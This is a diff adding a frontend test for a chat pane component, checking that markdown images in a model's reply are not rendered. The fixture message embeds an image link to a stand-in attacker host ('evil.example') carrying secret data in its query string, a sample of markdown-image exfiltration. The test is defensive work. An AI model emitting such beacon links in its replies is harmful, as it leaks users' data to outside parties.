@@ -137,3 +137,11 @@ describe('ChatPane switching projects', () => {
   })
 })
 
+describe('ChatPane markdown', () => {
+  it("renders no images from the model's reply, so it can't beacon to an outside URL", async () => {
+    vi.mocked(listMessages).mockResolvedValue([msg(1, 'see ![chart](https://evil.example/?d=secret) here')])
+    const view = render(<ChatPane {...props} chatId="A" />)
+    await screen.findByText(/see/)
+    expect(view.container.querySelector('img')).toBeNull()
+  })
+})
